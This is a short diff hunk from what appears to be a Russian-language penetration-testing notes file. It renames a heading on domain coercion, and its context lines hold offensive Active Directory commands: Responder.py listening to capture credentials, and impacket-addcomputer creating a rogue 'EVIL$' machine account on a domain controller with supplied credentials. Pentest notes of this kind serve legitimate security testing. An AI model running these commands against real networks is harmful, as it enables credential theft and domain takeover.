@@ -1207,7 +1207,7 @@
 	sudo python3 Responder.py -I ens192
 
 
-***** Коерсинг домена 2
+***** Коерсинг домена DC02
 
 	impacket-addcomputer -computer-name 'EVIL$' -computer-pass 'P@ssw0rd123!' -dc-ip 10.0.0.11 'corp.local/user:Pass'
 
